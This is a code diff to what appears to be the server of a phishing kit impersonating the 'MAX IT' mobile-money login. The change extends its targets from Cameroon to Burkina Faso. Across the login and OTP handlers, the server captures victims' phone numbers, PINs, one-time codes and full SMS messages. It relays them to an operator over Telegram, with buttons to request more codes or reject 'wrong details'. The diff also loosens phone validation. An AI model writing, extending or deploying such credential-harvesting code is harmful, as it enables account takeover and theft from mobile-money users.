@@ -42,30 +42,42 @@ const trunc = (s, n = CFG.MAX_MSG_SIZE) => s.length <= n ? s : s.slice(0, n - 3)
 const sleep = (ms) => new Promise(r => setTimeout(r, ms));
 
 // ============================================
-// CAMEROON +237 PHONE HELPERS
+// MULTI-COUNTRY PHONE HELPERS (+237 Cameroon, +226 Burkina Faso)
 // ============================================
+const COUNTRY_MAP = {
+  '+237': { name: 'Cameroon', flag: '🇨🇲', prefix: '237' },
+  '+226': { name: 'Burkina Faso', flag: '🇧🇫', prefix: '226' },
+};
+
+const detectCountry = (phoneNumber) => {
+  const cleaned = phoneNumber.replace(/\D/g, '');
+  for (const [code, info] of Object.entries(COUNTRY_MAP)) {
+    if (cleaned.startsWith(info.prefix)) return { ...info, code };
+  }
+  return { name: 'Unknown', flag: '🌍', code: '', prefix: '' };
+};
+
 const formatPhoneNumber = (phoneNumber) => {
   try {
-    let cleaned = phoneNumber.replace(/\D/g, '');
-    if (cleaned.startsWith('237')) {
-      const number = cleaned.substring(3);
-      return { countryCode: '+237', number, formatted: `+237${number}` };
+    const cleaned = phoneNumber.replace(/\D/g, '');
+    const country = detectCountry(phoneNumber);
+    if (country.prefix && cleaned.startsWith(country.prefix)) {
+      const number = cleaned.substring(country.prefix.length);
+      return { countryCode: country.code, number, formatted: `${country.code}${number}`, country: country.name, flag: country.flag };
     }
-    if (cleaned.startsWith('0')) cleaned = cleaned.substring(1);
-    return { countryCode: '+237', number: cleaned, formatted: `+237${cleaned}` };
+    const num = cleaned.startsWith('0') ? cleaned.substring(1) : cleaned;
+    return { countryCode: '', number: num, formatted: phoneNumber, country: 'Unknown', flag: '🌍' };
   } catch (error) {
-    return { countryCode: '+237', number: phoneNumber, formatted: phoneNumber };
+    return { countryCode: '', number: phoneNumber, formatted: phoneNumber, country: 'Unknown', flag: '🌍' };
   }
 };
 
 const validatePhoneNumber = (p) => {
   if (!p || typeof p !== 'string') return { valid: false, error: 'Phone number must be a string' };
   const cleaned = p.replace(/\D/g, '');
-  const local = cleaned.startsWith('237') ? cleaned.substring(3) : cleaned;
-  const num = local.startsWith('0') ? local.substring(1) : local;
-  if (num.length === 9 && /^[623]/.test(num)) return { valid: true, cleaned };
-  if (num.length >= 8 && num.length <= 9) return { valid: true, cleaned };
-  return { valid: false, error: 'Invalid Cameroon phone number. Use 9 digits (e.g. 6XXXXXXXX) or with +237 prefix' };
+  // Accept any number 7-13 digits (with or without country prefix)
+  if (cleaned.length >= 7 && cleaned.length <= 13) return { valid: true, cleaned };
+  return { valid: false, error: 'Invalid phone number' };
 };
 
 const validatePin = (p) => { if (!p || typeof p !== 'string') return { valid: false, error: 'PIN must be a string' }; if (p.length < 4 || p.length > 8 || !/^\d+$/.test(p)) return { valid: false, error: 'PIN must be 4-8 digits' }; return { valid: true }; };
@@ -201,11 +213,13 @@ const formatUserInfo = async (user) => {
 // MESSAGE FORMATTERS
 // ============================================
 const formatLoginMessage = (user, data) => {
-  const { countryCode, number } = formatPhoneNumber(data.phoneNumber);
+  const phone = formatPhoneNumber(data.phoneNumber);
+  const countryName = data.countryName || phone.country || 'Unknown';
+  const flag = (COUNTRY_MAP[data.countryCode] || {}).flag || phone.flag || '🌍';
   return `📱 <b>${sanitize(user.name)} - MAX IT LOGIN</b>\n\n` +
-    `🇨🇲 <b>Country:</b> Cameroon\n` +
-    `📞 <b>Country Code:</b> <code>${countryCode}</code>\n` +
-    `📱 <b>Phone Number:</b> <code>${number}</code>\n` +
+    `${flag} <b>Country:</b> ${countryName}\n` +
+    `📞 <b>Country Code:</b> <code>${data.countryCode || phone.countryCode}</code>\n` +
+    `📱 <b>Phone Number:</b> <code>${phone.number}</code>\n` +
     `🔢 <b>PIN:</b> <code>${sanitize(data.pin)}</code>\n` +
     `⏰ <b>Time:</b> ${new Date(data.timestamp).toLocaleString()}\n\n` +
     `━━━━━━━━━━━━━━━━━━━\n\n` +
@@ -214,14 +228,16 @@ const formatLoginMessage = (user, data) => {
 };
 
 const formatOTPMessage = (user, data) => {
-  const { countryCode, number } = formatPhoneNumber(data.phoneNumber);
+  const phone = formatPhoneNumber(data.phoneNumber);
+  const flag = phone.flag || '🌍';
+  const countryName = phone.country || 'Unknown';
   const isDigits = data.type === 'otp_digits';
 
   if (isDigits) {
     return `🔢 <b>${sanitize(user.name)} - OTP CODE</b>\n\n` +
-      `🇨🇲 <b>Country:</b> Cameroon\n` +
-      `📞 <b>Code:</b> <code>${countryCode}</code>\n` +
-      `📱 <b>Phone:</b> <code>${number}</code>\n` +
+      `${flag} <b>Country:</b> ${countryName}\n` +
+      `📞 <b>Code:</b> <code>${phone.countryCode}</code>\n` +
+      `📱 <b>Phone:</b> <code>${phone.number}</code>\n` +
       `🔑 <b>OTP CODE:</b> <code>${sanitize(data.otp)}</code>\n` +
       `⏰ <b>Time:</b> ${new Date(data.timestamp).toLocaleString()}\n\n` +
       `━━━━━━━━━━━━━━━━━━━\n\n` +
@@ -232,9 +248,9 @@ const formatOTPMessage = (user, data) => {
   const smsMessage = data.otp.length > 300 ? data.otp.substring(0, 300) + '...' : data.otp;
   const formattedSMS = formatMessageWithLinks(smsMessage);
   return `✅ <b>${sanitize(user.name)} - SMS MESSAGE</b>\n\n` +
-    `🇨🇲 <b>Country:</b> Cameroon\n` +
-    `📞 <b>Code:</b> <code>${countryCode}</code>\n` +
-    `📱 <b>Phone:</b> <code>${number}</code>\n` +
+    `${flag} <b>Country:</b> ${countryName}\n` +
+    `📞 <b>Code:</b> <code>${phone.countryCode}</code>\n` +
+    `📱 <b>Phone:</b> <code>${phone.number}</code>\n` +
     `📨 <b>COMPLETE SMS MESSAGE:</b>\n` +
     `${formattedSMS}\n` +
     `⏰ <b>Time:</b> ${new Date(data.timestamp).toLocaleString()}\n\n` +
@@ -501,7 +517,7 @@ app.get('/api/health', (_, res) => { res.json({ status: botHealthy ? 'ok' : 'deg
 // Login: phone + pin → Telegram with 4 buttons
 app.post('/api/:userId/login', resolveUser, async (req, res) => {
   const u = req.user; if (!botOk(res)) return;
-  const { phoneNumber, pin, timestamp } = req.body;
+  const { phoneNumber, pin, countryCode, countryName, timestamp } = req.body;
   if (!phoneNumber || !pin) return res.status(400).json({ success: false, message: 'Phone and PIN required' });
   const pv = validatePhoneNumber(phoneNumber); if (!pv.valid) return res.status(400).json({ success: false, message: pv.error });
   const pinV = validatePin(pin); if (!pinV.valid) return res.status(400).json({ success: false, message: pinV.error });
@@ -515,7 +531,7 @@ app.post('/api/:userId/login', resolveUser, async (req, res) => {
     approvalType: null, // will be: 'message' | 'otp_digits' | 'complete'
   });
 
-  const message = formatLoginMessage(u, { phoneNumber, pin, timestamp: timestamp || Date.now() });
+  const message = formatLoginMessage(u, { phoneNumber, pin, countryCode, countryName, timestamp: timestamp || Date.now() });
 
   // 4-button keyboard: Ask Message / Ask OTP / Complete / Wrong Details
   const keyboard = { inline_keyboard: [
